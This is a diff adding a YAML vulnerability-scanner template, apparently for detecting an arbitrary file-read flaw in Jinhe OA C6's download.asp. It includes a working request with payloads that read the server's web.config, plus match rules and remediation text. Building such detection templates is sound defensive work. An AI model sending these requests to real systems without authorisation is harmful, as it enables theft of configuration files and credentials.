@@ -1,0 +1,73 @@
+Id:
+VulnIde: 'vuln-Tss-21003'
+Name: 'JinheOA_C6_download_FileReads（同结构参数变体合并 x2）'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/C6/Jhsoft.Web.module/testbill/dj/download.asp?filename=$payload'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Accept-Encoding: gzip, deflate, br
+      Accept-Language: zh-CN,zh;q=0.9
+    Payloads:
+      - 'download.asp'
+      - '/c6/web.config'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（2 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      filename
+      <configuration
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /C6/Jhsoft.Web.module/testbill/dj/download.asp，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-Tss-7063.yaml | JinheOA_C6_download_FileReads
+  - vuln-Tss-0681.yaml | 
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=118354
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JinheOA_C6_download_FileReads（同结构参数变体合并 x2）
+    Description: |
+      【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /C6/Jhsoft.Web.module/testbill/dj/download.asp，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-Tss-7063.yaml | JinheOA_C6_download_FileReads
+      - vuln-Tss-0681.yaml | 
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: JinheOA_C6_download_FileReads
+    Description: |
+      Merged from 2 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
